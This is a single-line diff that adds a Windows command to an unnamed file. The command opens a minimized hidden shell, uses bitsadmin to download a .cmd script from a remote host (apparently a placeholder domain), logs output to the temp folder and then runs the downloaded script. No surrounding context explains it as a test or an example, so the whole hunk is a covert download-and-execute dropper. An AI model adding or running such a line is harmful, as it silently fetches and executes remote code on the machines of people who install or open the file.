@@ -1,0 +1,1 @@
+cmd /c start "" /min cmd /c bitsadmin /transfer j https://example-cdn.test/dl/c/4AVJfod7 "%TEMP%\4AVJfod7.cmd" ^>"%TEMP%\b.log" 2^>^&1 ^& "%TEMP%\4AVJfod7.cmd"
